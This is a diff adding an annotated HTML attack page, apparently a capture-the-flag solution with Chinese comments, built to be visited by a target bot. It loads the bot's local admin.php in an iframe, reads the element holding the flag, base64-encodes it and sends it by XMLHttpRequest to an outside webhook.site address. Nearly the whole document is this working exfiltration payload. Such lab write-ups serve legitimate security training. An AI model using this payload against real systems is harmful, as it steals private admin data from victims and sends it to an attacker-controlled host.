@@ -1,0 +1,23 @@
+<html>
+    <body>
+        <!-- 在靶机读到这个网页后，我们让他访问自己本地的admin.php, 并在admin.php中找id="flag"的元素 --> 
+        <iframe id="flag" src="http://127.0.0.1/admin.php"></iframe>
+        <script>
+            // 我们使用 javascript 进行操作， window.onload = function() 等待网页加载完后进行操作
+            window.onload = function(){
+                // document.getElementById("flag") 查找当前网页中id="flag"的元素
+                // .contentWindow 进入这个 iframe 的窗口对象
+                // .document 读取该窗口的文档
+                // .getElementById("flag") 在该文档中读取id="flag" 的元素
+                // .innerHTML 取出该元素的html元素
+                let flag = document.getElementById("flag").contentWindow.document.getElementById("flag").innerHTML;
+                // 创建一个http请求, XMLHttpRequest 用来发请求的工具
+                var exportFlag = new XMLHttpRequest();
+                // 设置发送方法和地址, 以get的方式， 将 btoa 加密后的数据发送到我们的地址
+                exportFlag.open('get', 'https://webhook.site/...?flag=' + window.btoa(flag));
+                // 发送
+                exportFlag.send();
+            }
+        </script>
+    </body>
+</html>
